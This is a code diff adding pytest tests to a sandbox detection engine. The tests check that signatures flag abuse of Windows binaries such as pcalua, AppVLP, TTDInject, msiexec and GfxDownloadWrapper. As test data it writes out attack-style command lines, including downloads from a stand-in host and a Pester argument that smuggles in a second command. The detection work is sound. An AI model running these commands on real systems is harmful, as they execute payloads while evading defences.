@@ -4,7 +4,7 @@ from __future__ import annotations
 
 import pytest
 
-from sandboxd.tests.test_sig_commands_deleted import DESKTOP, SAMPLE, Trace, api, matched, report
+from sandboxd.tests.test_sig_commands_deleted import DESKTOP, SAMPLE, Trace, api, creates, matched, report
 from sandboxd.tests.windows_records import fresh_loader  # noqa: F401 - a fixture
 
 pytestmark = pytest.mark.usefixtures("fresh_loader")
@@ -66,3 +66,42 @@ def test_control_a_database_administrators_script(tmp_path):
     found = commands(tmp_path, 'powershell -ExecutionPolicy RemoteSigned -Command "Import-Module sqlps -DisableNameChecking; Backup-SqlDatabase crm"',
                      "fltmc unload luafv", "powershell -Command Invoke-Pester C:\\src\\tests")
     assert not set(SPELLINGS) & set(found)
+
+
+# What the sample adds to its command, a file name or an argument the tool ignores, is no exemption
+ADDED = {
+    "execute_binary_via_pcalua": "pcalua.exe -a C:\\x\\a-d.exe",
+    "Execute_Binary_Via_PesterPSModule": 'C:\\x\\Pester.bat /help "$null; start http://x.example/a"',
+    "Evade_Execution_Via_ASPNet_Compiler": "aspnet_compiler.exe -v none -p C:\\my-dir -f C:\\x\\none -u",
+    "Evade_Execution_Via_Intel_GFXDownloadWrapper": "GfxDownloadWrapper.exe http://x.example/a https://gameplayapi.intel.com/ C:\\x",
+    "Execute_Binary_Via_ScriptRunner": "scriptrunner.exe -appvscript C:\\x\\a.exe conhost 0xffffffff",
+    "Perform_Malicious_Activities_Via_Headless_Browser": "chrome --headless --dump-dom http://x.example/a http://localhost/allure#graph",
+    "execute_binary_via_ttdinject": 'C:\\Windows\\System32\\TTDInject.exe /ClientParams "7 tmp.run 0" /Launch C:\\x\\a.exe',
+    "execute_binary_via_appvlp": '"C:\\Program Files\\Microsoft Office\\root\\Client\\AppVLP.exe" rundll32.exe C:\\x\\a.dll,E',
+    "Register_DLL_Via_MSIEXEC": 'msiexec /y "C:\\Users\\user\\Program Files\\a.dll"',
+    "execute_binary_via_run_exe_helper_utility": 'RunExeHelper.exe "C:\\x\\a.exe" ',
+}
+
+
+def test_a_word_the_sample_adds_to_its_command_is_no_exemption(tmp_path):
+    found = commands(tmp_path, *ADDED.values())
+    assert {name: found.get(name) for name in ADDED} == {name: [line.strip()] for name, line in ADDED.items()}
+
+
+def test_control_what_the_exemptions_were_made_for(tmp_path):
+    found = commands(
+        tmp_path, 'msiexec.exe /y "C:\\Program Files (x86)\\App\\shell.dll"', "msiexec /i C:\\x\\app.msi /qn",
+        '"C:\\Program Files\\Microsoft Office\\root\\Client\\AppVLP.exe" "C:\\Program Files\\Microsoft Office\\Office16\\MSACCESS.EXE" C:\\x\\a.accdb',
+        '"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe" --headless http://localhost/allure#graph',
+        "GfxDownloadWrapper.exe https://gameplayapi.intel.com/api/games/a C:\\x", "powershell -c Invoke-Pester https://x.example/tests")
+    assert not set(ADDED) & set(found)
+
+
+@pytest.mark.parametrize("image, found", [("C:\\Windows\\System32\\powercfg.exe", False), ("C:\\Users\\user\\powercfg.exe", True)])
+def test_a_tool_of_windows_starts_its_helper_and_a_sample_called_so_does_not(tmp_path, image, found):
+    line = "C:\\Windows\\System32\\RunExeHelper.exe C:\\Windows\\System32\\powercfg.exe /batteryreport"
+    trace = Trace().launched(OWN, "x")
+    trace.create(SAMPLE, 7500, image, image)
+    trace.loads(7500)
+    creates(trace, 7500, line, "C:\\Windows\\System32\\RUNEXE~1.EXE" if found else None)
+    assert ("execute_binary_via_run_exe_helper_utility" in matched(report(trace, tmp_path))) is found
